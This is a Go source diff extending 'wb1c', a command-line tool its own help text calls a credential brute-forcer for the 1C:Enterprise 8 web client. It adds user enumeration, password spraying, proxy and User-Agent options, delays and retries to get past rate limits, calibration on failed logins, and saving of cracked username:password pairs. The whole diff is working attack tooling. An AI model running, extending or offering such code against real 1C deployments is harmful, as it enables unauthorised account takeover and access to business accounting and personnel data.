 	threadsFlag := flag.Int("t", 1, "Количество параллельных потоков")
 	outputFlag := flag.String("o", "", "Файл для сохранения результатов")
+	versionFlag := flag.String("V", "", "Версия 1С вручную (напр. 8.3.24.1691), если не определяется автоматически")
+	localeFlag := flag.String("locale", "", "Язык публикации (ru_RU, en_US ...); определяется автоматически")
+	probeFlag := flag.Bool("probe", false, "Только диагностика: показать версию, локаль, ответы сервера и URL; не перебирать")
+	proxyFlag := flag.String("proxy", "", "Прокси: http://host:port, https://... или socks5://host:port")
+	timeoutFlag := flag.Int("timeout", 30, "Таймаут HTTP-запроса, секунд")
+	delayFlag := flag.Int("delay", 0, "Пауза между попытками в каждом потоке, мс")
+	retriesFlag := flag.Int("retries", 2, "Повторы при сетевых ошибках и HTTP 429/5xx")
+	uaFlag := flag.String("ua", defaultUA, "User-Agent")
+
+	flag.Usage = func() {
+		fmt.Fprintf(os.Stderr, "wb1c — перебор учётных данных веб-клиента 1С:Предприятие 8\n\n")
+		fmt.Fprintf(os.Stderr, "Использование: wb1c [флаги] <URL>\n")
+		fmt.Fprintf(os.Stderr, "  Флаги можно указывать до или после URL. URL — адрес публикации, напр. https://host/base\n\n")
+		fmt.Fprintf(os.Stderr, "Флаги:\n")
+		flag.PrintDefaults()
+		fmt.Fprintf(os.Stderr, "\nПримеры:\n")
+		fmt.Fprintf(os.Stderr, "  wb1c -probe https://host/base\n")
+		fmt.Fprintf(os.Stderr, "  wb1c -u admin -p pass https://host/base\n")
+		fmt.Fprintf(os.Stderr, "  wb1c -u admin -P pass.txt -t 10 -delay 200 https://host/base/en_US\n")
+		fmt.Fprintf(os.Stderr, "  wb1c -V 8.3.24.1691 -u admin -p pass https://host/base\n")
+	}
+
 	flag.Parse()
 	flag.Visit(func(f *flag.Flag) {
 		if f.Name == "p" {
@@ -470,45 +1222,111 @@ func main() {
 		}
 	})
 
-	// Если URL не нашли в args (не начинается с http), проверяем остаток от flag.Parse
-	if baseURL == "" {
+	if baseURLArg == "" {
 		if args := flag.Args(); len(args) > 0 {
-			baseURL = args[0]
+			baseURLArg = args[0]
 		}
 	}
-	if baseURL == "" {
-		log.Fatal("URL не указан!\nИспользование: wb1c [флаги] <URL>\n  Флаги можно указывать до или после URL.")
-	}
-	if !strings.HasPrefix(baseURL, "http") {
-		log.Fatalf("Некорректный URL: %s", baseURL)
+	if baseURLArg == "" {
+		flag.Usage()
+		log.Fatal("URL не указан!")
 	}
 
-	version, err := getVersion(baseURL)
-	if err != nil || version == "" {
-		log.Fatalf("Не удалось определить версию! URL: %s, ошибка: %v", baseURL, err)
+	givenURL, rootURL, localeIn, err := normalizeURL(baseURLArg)
+	if err != nil {
+		log.Fatalf("Некорректный URL %q: %v", baseURLArg, err)
+	}
+
+	httpCfg.proxy = *proxyFlag
+	httpCfg.timeout = time.Duration(*timeoutFlag) * time.Second
+	if *timeoutFlag <= 0 {
+		httpCfg.timeout = 30 * time.Second
+	}
+	httpCfg.retries = *retriesFlag
+	if httpCfg.retries < 0 {
+		httpCfg.retries = 0
+	}
+	if *uaFlag != "" {
+		httpCfg.ua = *uaFlag
+	}
+	if err := setupHTTP(); err != nil {
+		log.Fatalf("%v", err)
+	}
+
+	d := discover(givenURL, rootURL, localeIn)
+	if *localeFlag != "" {
+		loc := normalizeLocale(*localeFlag)
+		if loc == "" {
+			log.Fatalf("Некорректная локаль %q (ожидается вид ru_RU / en_US)", *localeFlag)
+		}
+		d.Locale = loc
+		d.LocaleFrom = "задана -locale"
+		d.addLocale(loc)
+		d.LoginCandidates = buildEndpointCandidates("login", givenURL, rootURL, d)
+		d.UsersCandidates = buildEndpointCandidates("users", givenURL, rootURL, d)
+	}
+
+	version := d.Version
+	if *versionFlag != "" {
+		v := strings.TrimSpace(*versionFlag)
+		if !reVersionStrict.MatchString(v) {
+			log.Fatalf("Некорректная версия %q (ожидается вид 8.3.24.1691)", *versionFlag)
+		}
+		version = v
+		d.Version = v
+		d.VersionFrom = "задано -V"
+	}
+
+	// Режим только диагностики
+	if *probeFlag {
+		printDiscovery(d)
+		if users, used, err := fetchUsers(d); err == nil {
+			fmt.Fprintf(os.Stderr, "\n  %sСписок пользователей доступен:%s %d шт. (%s)\n", clGreen, clReset, len(users), used)
+			for i, u := range users {
+				if i >= 10 {
+					fmt.Fprintf(os.Stderr, "    ... ещё %d\n", len(users)-10)
+					break
+				}
+				fmt.Fprintf(os.Stderr, "    %s\n", u)
+			}
+		} else {
+			fmt.Fprintf(os.Stderr, "\n  %sСписок пользователей недоступен:%s %v\n", clYellow, clReset, err)
+		}
+		if d.Version == "" {
+			fmt.Fprintf(os.Stderr, "\n  %sВерсия не определена — используйте -V 8.3.xx.xxxx или проверьте URL публикации.%s\n", clYellow, clReset)
+			os.Exit(1)
+		}
+		fmt.Fprintln(os.Stderr)
+		os.Exit(0)
 	}
 
 	// Режим только получения списка пользователей
-	if *getUsersFlag && *userFlag == "" && *usersFileFlag == "" && !passwordFlagSet && *passwordsFileFlag == "" {
-		users, err := fetchUsers(baseURL)
+	usersOnly := *getUsersFlag && *userFlag == "" && *usersFileFlag == "" && !passwordFlagSet && *passwordsFileFlag == ""
+	if usersOnly {
+		users, used, err := fetchUsers(d)
 		if err != nil {
 			log.Fatalf("Не удалось получить список пользователей: %v", err)
 		}
 		if len(users) == 0 {
 			log.Fatal("Не удалось получить список пользователей!")
 		}
-		log.Printf("Найдено пользователей: %d", len(users))
+		log.Printf("Найдено пользователей: %d (%s)", len(users), used)
 		for _, user := range users {
 			fmt.Println(user)
 		}
 		if *outputFlag != "" {
-			if err := os.WriteFile(*outputFlag, []byte(strings.Join(users, "\n")), 0644); err != nil {
+			if err := os.WriteFile(*outputFlag, []byte(strings.Join(users, "\n")+"\n"), 0644); err != nil {
 				log.Printf("Ошибка сохранения: %v", err)
 			} else {
 				log.Printf("Список сохранён в %s", *outputFlag)
 			}
 		}
 		os.Exit(0)
+	}
+
+	if version == "" {
+		printVersionFailure(baseURLArg, d)
+		os.Exit(1)
 	}
 
 	// Загружаем пользователей
@@ -527,7 +1345,7 @@ func main() {
 		}
 	}
 	if *getUsersFlag {
-		fetched, err := fetchUsers(baseURL)
+		fetched, _, err := fetchUsers(d)
 		if err != nil {
 			log.Printf("Ошибка получения пользователей с сервера: %v", err)
 		} else {
@@ -576,12 +1394,33 @@ func main() {
 		pwTotal = len(sprayPws)
 	}
 
+	// Калибровка: выбираем рабочий URL входа и запоминаем ответ сервера на заведомо неверные данные.
+	cal, err := calibrate(d, version, d.Locale)
+	if err != nil {
+		log.Fatalf("Не удалось определить URL входа: %v\nЗапустите с -probe для диагностики.", err)
+	}
+	if cal.Warning != "" {
+		log.Printf("%sПредупреждение:%s %s", clYellow, clReset, cal.Warning)
+	}
+
 	// Ctrl+C
+	st := &runStats{}
 	sigChan := make(chan os.Signal, 1)
 	signal.Notify(sigChan, os.Interrupt, syscall.SIGTERM)
+	var outFile *os.File
+	var outMu sync.Mutex
 	go func() {
 		<-sigChan
-		fmt.Fprintln(os.Stderr, "\nПрервано.")
+		outMu.Lock()
+		if outFile != nil {
+			outFile.Sync()
+			outFile.Close()
+		}
+		outMu.Unlock()
+		fmt.Fprintf(os.Stderr, "\n%sПрервано.%s проверено: %d, найдено: %d\n", clYellow, clReset, st.tried.Load(), st.hits.Load())
+		if *outputFlag != "" && st.hits.Load() > 0 {
+			fmt.Fprintf(os.Stderr, "Найденное сохранено в %s\n", *outputFlag)
+		}
 		os.Exit(0)
 	}()
 
@@ -596,22 +1435,30 @@ func main() {
 	if sprayMode {
 		modeStr = clYellow + "спрей" + clReset
 	}
+	localeShow := d.Locale
+	if localeShow == "" {
+		localeShow = "-"
+	}
 	fmt.Fprintln(os.Stderr)
-	fmt.Fprintf(os.Stderr, "  %sЦель:%s    %s%s%s  %s(v%s)%s\n",
-		clBold, clReset, clCyan+clBold, baseURL, clReset, clGray, version, clReset)
+	fmt.Fprintf(os.Stderr, "  %sЦель:%s    %s%s%s  %s(v%s, %s)%s\n",
+		clBold, clReset, clCyan+clBold, d.GivenURL, clReset, clGray, version, localeShow, clReset)
+	fmt.Fprintf(os.Stderr, "  %sВход:%s    %s%s%s\n", clBold, clReset, clGray, cal.LoginURL, clReset)
 	fmt.Fprintf(os.Stderr, "  %sРежим:%s   %s  %s|%s  польз.: %s%d%s  %s|%s  паролей: %s%d%s  %s|%s  попыток: %s%d%s\n",
 		clBold, clReset, modeStr,
 		clGray, clReset, clBold, len(users), clReset,
 		clGray, clReset, clBold, pwTotal, clReset,
 		clGray, clReset, clBold, total, clReset)
-	fmt.Fprintf(os.Stderr, "  %sПотоков:%s %s%d%s\n\n",
-		clBold, clReset, clBold, workers, clReset)
+	fmt.Fprintf(os.Stderr, "  %sПотоков:%s %s%d%s", clBold, clReset, clBold, workers, clReset)
+	if *delayFlag > 0 {
+		fmt.Fprintf(os.Stderr, "  %s|%s  пауза: %s%d мс%s", clGray, clReset, clBold, *delayFlag, clReset)
+	}
+	fmt.Fprintf(os.Stderr, "\n\n")
 
 	jobs := make(chan job, workers*4)
 	var wg sync.WaitGroup
 	var mu sync.Mutex
-	var tried int64
 	var results []string
+	hitColor := clGreen + clBold
 
 	start := time.Now()
 
@@ -627,7 +1474,7 @@ func main() {
 			for {
 				select {
 				case <-ticker.C:
-					n := atomic.LoadInt64(&tried)
+					n := st.tried.Load()
 					elapsed := time.Since(start).Seconds()
 					speed := 0.0
 					if elapsed > 0.5 {
@@ -655,28 +1502,74 @@ func main() {
 		}()
 	}
 
+	delay := time.Duration(*delayFlag) * time.Millisecond
+	if delay < 0 {
+		delay = 0
+	}
+
+	writeHit := func(username, password string) {
+		if *outputFlag == "" {
+			return
+		}
+		if outFile == nil {
+			f, err := os.OpenFile(*outputFlag, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0644)
+			if err != nil {
+				log.Printf("Ошибка открытия файла результатов: %v", err)
+				return
+			}
+			outFile = f
+		}
+		if _, err := fmt.Fprintf(outFile, "%s:%s\n", username, password); err != nil {
+			log.Printf("Ошибка записи результата: %v", err)
+		}
+	}
+
 	for i := 0; i < workers; i++ {
 		wg.Add(1)
 		go func() {
 			defer wg.Done()
 			for j := range jobs {
-				n := atomic.AddInt64(&tried, 1)
+				n := st.tried.Add(1)
 				if *verboseFlag {
 					log.Printf("[%d/%d] %s:%s", n, total, j.username, j.password)
 				}
-				if checkCredentials(baseURL, version, j.username, j.password) {
+				token, terr := generateAuthToken(j.password, j.username)
+				if terr != nil {
+					st.netErr.Add(1)
+					continue
+				}
+				resp := loginAttempt(cal.LoginURL, version, d.Locale, token)
+				switch {
+				case resp.Err != "":
+					st.netErr.Add(1)
+				case resp.Status == 429:
+					st.http429.Add(1)
+				case resp.Status == 403:
+					st.http403.Add(1)
+				case resp.Status == 400 && reNoLicense.Match(resp.Body):
+					if st.noLic.CompareAndSwap(false, true) {
+						log.Printf("%s!%s Сервер сообщает об отсутствии свободных лицензий (HTTP 400) — часть попыток может быть отклонена", clYellow, clReset)
+					}
+				}
+				if isLoginSuccess(resp, cal) {
 					mu.Lock()
+					st.hits.Add(1)
 					results = append(results, fmt.Sprintf("%s:%s", j.username, j.password))
+					writeHit(j.username, j.password)
 					if !*verboseFlag {
 						fmt.Fprintf(os.Stderr, "\r%-80s\r", "")
 					}
 					fmt.Printf("%s[+]%s %s%s%s : %s%s%s\n",
-						clGreen+clBold, clReset,
+						hitColor, clReset,
 						clCyan, j.username, clReset,
 						clYellow, j.password, clReset)
 					mu.Unlock()
+					logout(cal.LoginURL, resp)
 				} else if *verboseFlag {
 					log.Printf("%s[-]%s %s:%s", clGray, clReset, j.username, j.password)
+				}
+				if delay > 0 {
+					time.Sleep(delay)
 				}
 			}
 		}()
@@ -690,7 +1583,7 @@ func main() {
 			}
 		}
 	} else {
-		// Брут: for user → for password, пароли стримятся из файла
+		// Брут: for password → for user, пароли стримятся из файла
 		for _, pass := range inlinePws {
 			for _, user := range users {
 				jobs <- job{user, pass}
@@ -713,17 +1606,23 @@ func main() {
 	if len(results) > 0 {
 		foundColor = clGreen + clBold
 	}
-	fmt.Fprintf(os.Stderr, "  %sЗавершено%s  %s|%s  проверено: %s%d%s  %s|%s  найдено: %s%d%s  %s|%s  время: %s%s%s\n\n",
+	fmt.Fprintf(os.Stderr, "  %sЗавершено%s  %s|%s  проверено: %s%d%s  %s|%s  найдено: %s%d%s  %s|%s  время: %s%s%s\n",
 		clBold, clReset,
-		clGray, clReset, clBold, tried, clReset,
+		clGray, clReset, clBold, st.tried.Load(), clReset,
 		clGray, clReset, foundColor, len(results), clReset,
 		clGray, clReset, clCyan, elapsed, clReset)
 
-	if *outputFlag != "" && len(results) > 0 {
-		if err := os.WriteFile(*outputFlag, []byte(strings.Join(results, "\n")), 0644); err != nil {
-			log.Printf("Ошибка сохранения: %v", err)
-		} else {
-			log.Printf("Результаты сохранены в %s", *outputFlag)
-		}
+	if st.netErr.Load() > 0 || st.http429.Load() > 0 || st.http403.Load() > 0 {
+		fmt.Fprintf(os.Stderr, "  %sОшибки:%s сетевых: %d  HTTP 429: %d  HTTP 403: %d\n",
+			clGray, clReset, st.netErr.Load(), st.http429.Load(), st.http403.Load())
+	}
+	if st.hits.Load() > 0 && *outputFlag != "" {
+		fmt.Fprintf(os.Stderr, "  %sРезультаты сохранены в %s%s\n", clGray, *outputFlag, clReset)
+	}
+	fmt.Fprintln(os.Stderr)
+
+	if outFile != nil {
+		outFile.Sync()
+		outFile.Close()
 	}
 }
